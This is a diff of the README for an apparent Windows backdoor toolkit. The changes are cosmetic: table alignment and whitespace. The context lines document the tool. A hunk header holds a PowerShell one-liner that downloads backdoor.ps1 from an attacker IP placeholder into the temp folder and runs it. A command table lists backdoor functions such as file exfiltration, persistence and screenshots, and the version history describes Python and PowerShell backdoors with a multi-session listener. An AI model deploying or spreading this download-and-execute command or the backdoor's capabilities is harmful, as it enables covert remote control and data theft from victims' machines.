@@ -79,7 +79,7 @@ iwr "http://<ATTACKER_IP>/backdoor.ps1" -OutFile "$env:TEMP\b.ps1"; powershell -
 ## Backdoor Commands (Sent via Listener)
 
 | Command | Python | PowerShell | Description |
-|---------|--------|------------|-------------|
+|---------|:------:|:----------:|-------------|
 | `cd <path>` | ✓ | ✓ | Change working directory |
 | `pwd` / `cwd` | ✓ | ✓ | Print working directory |
 | `download <file>` | ✓ | ✓ | Exfiltrate file (base64 encoded) |
@@ -91,7 +91,7 @@ iwr "http://<ATTACKER_IP>/backdoor.ps1" -OutFile "$env:TEMP\b.ps1"; powershell -
 | `unpersist` | ✓** | ✓ | Remove persistence |
 | `exit` | ✓ | ✓ | Terminate backdoor |
 
-* Requires `pip install pillow` on target
+* Requires `pip install pillow` on target  
 ** Requires compiled `.exe` (see Building below)
 
 ---
@@ -287,5 +287,4 @@ windows-backdoor-toolkit/
 
 ## Version History
 
-- **v1.0** — Initial release: Python + PowerShell backdoors, multi-session listener, persistence, file transfer, screenshots#   w i n d o w s - b a c k d o o r - t o o l k i t - T U I  
- 
+- **v1.0** — Initial release: Python + PowerShell backdoors, multi-session listener, persistence, file transfer, screenshots
